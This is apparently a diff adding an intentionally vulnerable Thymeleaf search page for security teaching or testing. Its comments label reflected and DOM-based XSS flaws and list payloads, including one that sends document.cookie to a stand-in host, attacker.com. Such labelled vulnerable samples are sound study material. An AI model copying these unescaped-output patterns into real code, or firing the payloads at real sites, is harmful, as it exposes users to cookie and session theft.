@@ -1,0 +1,41 @@
+<!DOCTYPE html>
+<html xmlns:th="http://www.thymeleaf.org">
+<head>
+    <!-- VULNERABILITY: Page title reflects user input without sanitization (XSS) -->
+    <title th:utext="${pageTitle}">Search</title>
+    <!-- VULNERABILITY: No Content-Security-Policy -->
+</head>
+<body>
+<h1>Search Page</h1>
+
+<form action="/search" method="GET">
+    <input type="text" name="q" th:value="${searchQuery}" placeholder="Search..." />
+    <button type="submit">Search</button>
+</form>
+
+<!-- VULNERABILITY: Reflected XSS - th:utext renders HTML without escaping -->
+<!-- Attack: /search?q=<script>alert(document.cookie)</script> -->
+<div id="search-results">
+    <h2>Results for: <span th:utext="${searchQuery}">query</span></h2>
+    <!--
+        VULNERABILITY: th:utext is used instead of th:text
+        th:utext = "unescaped text" = renders raw HTML = XSS
+        th:text  = escaped text = safe
+
+        Payloads:
+        - <script>alert('XSS')</script>
+        - <img src=x onerror="alert(document.cookie)">
+        - <svg onload="fetch('https://attacker.com?c='+document.cookie)">
+    -->
+    <p>Showing results for query: <b th:utext="${searchQuery}">none</b></p>
+</div>
+
+<!-- VULNERABILITY: DOM-based XSS via location.search -->
+<script>
+    // VULNERABILITY: DOM-based XSS - no sanitization of URL parameter
+    var query = new URLSearchParams(window.location.search).get('q');
+    document.getElementById('search-results').innerHTML += '<p>Also searching for: ' + query + '</p>';
+    // Attack: /search?q=<img src=x onerror=alert(1)>
+</script>
+</body>
+</html>
